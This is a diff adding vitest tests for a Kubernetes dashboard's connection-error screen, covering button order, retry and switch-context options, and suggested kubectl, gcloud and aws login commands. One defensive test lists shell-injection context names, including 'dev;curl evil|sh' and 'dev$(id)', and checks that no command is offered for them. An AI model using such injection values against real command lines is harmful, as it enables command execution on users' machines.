@@ -33,6 +33,7 @@ vi.mock('./ui/Tooltip', () => ({
   Tooltip: ({ children }: { children: ReactNode }) => children,
 }))
 
+import { NavCustomizationProvider } from '../context/NavCustomization'
 import {
   ConnectionErrorView,
   CopyableCommand,
@@ -52,6 +53,7 @@ function renderError(errorType: string, context: string): string {
 
 beforeEach(() => {
   capabilitiesMock.localTerminal = true
+  capabilitiesMock.clusterProxy = false
 })
 
 describe('ConnectionErrorView authentication guidance', () => {
@@ -180,8 +182,7 @@ describe('ConnectionErrorView kubeconfig guidance', () => {
   it('keeps the actionable error and context switch visible for a broken context', () => {
     const markup = renderError('config', 'prod')
 
-    expect(markup).toContain('Cannot Load Cluster Configuration')
-    expect(markup).toContain('Kubeconfig Problem')
+    expect(markup).toMatch(/<h2[^>]*>Kubeconfig Problem<\/h2>/)
     expect(markup).toContain('aria-expanded="false"')
     expect(markup).toContain('id="connection-raw-error"')
     expect(markup).toContain('safe error')
@@ -262,5 +263,149 @@ describe('ConnectionErrorView cluster proxy', () => {
     const markup = renderToStaticMarkup(<ConnectionErrorView connection={connection} onRetry={() => {}} isRetrying={false} />)
     expect(markup).toContain('aria-expanded="true"')
     expect(markup).toContain('socks5://bastion:1080')
+  })
+})
+
+// The class of the button that comes first, and of the one with a given label.
+function firstButtonClass(markup: string): string {
+  return markup.match(/<button[^>]*class="([^"]*)"[^>]*>(?:(?!<\/button>).)*?(Authenticate in terminal|Retry Connection|Back to [^<]*)/s)?.[1] ?? ''
+}
+function buttonClass(markup: string, label: string): string {
+  const at = markup.indexOf(label)
+  const open = markup.lastIndexOf('<button', at)
+  return markup.slice(open, at).match(/class="([^"]*)"/)?.[1] ?? ''
+}
+
+describe('ConnectionErrorView next step', () => {
+  it('leads a refused switch with the way back, says what still works, and keeps Retry', () => {
+    const markup = renderToStaticMarkup(
+      <ConnectionErrorView
+        connection={{ state: 'disconnected', context: 'staging-eu', errorType: 'timeout', error: 'safe error' }}
+        onRetry={() => {}}
+        isRetrying={false}
+        back={{ label: 'prod-us', onBack: () => {} }}
+        variant="switch"
+      />,
+    )
+    expect(markup).toContain('Couldn&#x27;t switch to')
+    expect(markup).toContain('You&#x27;re still on')
+    expect(firstButtonClass(markup)).toContain('btn-brand')
+    expect(buttonClass(markup, 'Back to prod-us')).toContain('btn-brand')
+    expect(buttonClass(markup, 'Retry Connection')).toContain('btn-secondary')
+    expect(markup.indexOf('Back to prod-us')).toBeLessThan(markup.indexOf('What to check'))
+    expect(markup).not.toContain('Switch context')
+  })
+
+  it('keeps Switch context beside Back when the host hides the header picker', () => {
+    const markup = renderToStaticMarkup(
+      <NavCustomizationProvider value={{ embedded: true }}>
+        <ConnectionErrorView
+          connection={{ state: 'disconnected', context: 'staging-eu', errorType: 'timeout', error: 'safe error' }}
+          onRetry={() => {}}
+          isRetrying={false}
+          back={{ label: 'prod-us', onBack: () => {} }}
+          variant="switch"
+        />
+      </NavCustomizationProvider>,
+    )
+    expect(markup).toContain('Back to prod-us')
+    expect(markup).toContain('Switch context')
+  })
+
+  it('leads expired credentials with the login, before the details, as the only primary button', () => {
+    const markup = renderError('auth', 'gke_project_us-east1_prod')
+    expect(buttonClass(markup, 'Authenticate in terminal')).toContain('btn-brand')
+    expect(buttonClass(markup, 'Retry Connection')).toContain('btn-secondary')
+    expect(markup.match(/btn-brand/g)).toHaveLength(1)
+    expect(markup.indexOf('Authenticate in terminal')).toBeLessThan(markup.indexOf('How to fix'))
+  })
+
+  it('leads with Retry when there is nothing to run and nowhere to go back to', () => {
+    const markup = renderError('timeout', 'prod')
+    expect(buttonClass(markup, 'Retry Connection')).toContain('btn-brand')
+    expect(markup.indexOf('Retry Connection')).toBeLessThan(markup.indexOf('What to check'))
+  })
+})
+
+describe('ConnectionErrorView credential plugin failure on a non-cloud context', () => {
+  it('offers a kubectl check of the context, never the plugin command', () => {
+    const hints = selectConnectionHints('auth', 'oidc@dev')
+    expect(hints?.authCommand?.command).toBe('kubectl --context oidc@dev version')
+
+    const markup = renderError('auth', 'oidc@dev')
+    expect(markup).toContain('>kubectl</span>')
+    expect(markup).toContain('aria-label="Run command in terminal"')
+    expect(markup).toContain('Authenticate in terminal')
+  })
+
+  it('checks the context by its name in the kubeconfig file', () => {
+    const hints = selectConnectionHints('auth', 'dev (secondary)', 'dev', undefined, true, true)
+    expect(hints?.authCommand?.command).toBe('kubectl --context dev version')
+  })
+
+  it('offers copy only after a refused switch', () => {
+    const markup = renderToStaticMarkup(
+      <ConnectionErrorView
+        connection={{ state: 'disconnected', context: 'oidc@dev', errorType: 'auth', error: 'safe error' }}
+        onRetry={() => {}}
+        isRetrying={false}
+        variant="switch"
+      />,
+    )
+    expect(markup).toContain('>kubectl</span>')
+    expect(markup).not.toContain('aria-label="Run command in terminal"')
+  })
+
+  it('offers the command for an OpenShift context name with slashes', () => {
+    expect(selectConnectionHints('auth', 'default/api-cluster:6443/kube:admin')?.authCommand?.command)
+      .toBe('kubectl --context default/api-cluster:6443/kube:admin version')
+  })
+
+  it('offers no command for a context name that is unsafe to type into a shell', () => {
+    for (const name of ['dev;curl evil|sh', 'dev cluster', 'dev$(id)', 'dev`id`', "dev'x", 'dev&x', 'dev|x', '/etc', '-dev']) {
+      expect(selectConnectionHints('auth', name)?.authCommand).toBeUndefined()
+    }
+  })
+
+  it('offers the same check when the credential plugin stopped responding', () => {
+    expect(selectConnectionHints('auth-plugin-stuck', 'oidc@dev')?.authCommand?.command).toBe('kubectl --context oidc@dev version')
+    const markup = renderError('auth-plugin-stuck', 'oidc@dev')
+    expect(markup).toContain('aria-label="Run command in terminal"')
+    expect(markup).toContain('aria-label="Copy command to clipboard"')
+
+    const switchMarkup = renderToStaticMarkup(
+      <ConnectionErrorView
+        connection={{ state: 'disconnected', context: 'oidc@dev', errorType: 'auth-plugin-stuck', error: 'safe error' }}
+        onRetry={() => {}}
+        isRetrying={false}
+        variant="switch"
+      />,
+    )
+    expect(switchMarkup).toContain('>kubectl</span>')
+    expect(switchMarkup).not.toContain('aria-label="Run command in terminal"')
+  })
+
+  it('does not offer the check on the timeout screen', () => {
+    expect(selectConnectionHints('timeout', 'oidc@dev')?.authCommand).toBeUndefined()
+    expect(renderError('timeout', 'oidc@dev')).not.toContain('>kubectl</span>')
+  })
+
+  it('keeps the cloud login commands for cloud contexts', () => {
+    expect(selectConnectionHints('auth', 'gke_project_us-east1_prod')?.authCommand?.command)
+      .toBe('gcloud auth login')
+    expect(selectConnectionHints('auth', 'arn:aws:eks:us-east-1:123456789012:cluster/prod')?.authCommand?.command)
+      .toBe('aws sso login')
+  })
+
+  it('stops promising background checks once automatic retries stopped', () => {
+    const markup = renderToStaticMarkup(
+      <ConnectionErrorView
+        connection={{ state: 'disconnected', context: 'oidc@dev', errorType: 'auth', error: 'safe error', autoRetryStopped: true }}
+        onRetry={() => {}}
+        isRetrying={false}
+      />,
+    )
+    expect(markup).not.toContain('in the background')
+    expect(markup).toContain('Retry Connection')
   })
 })
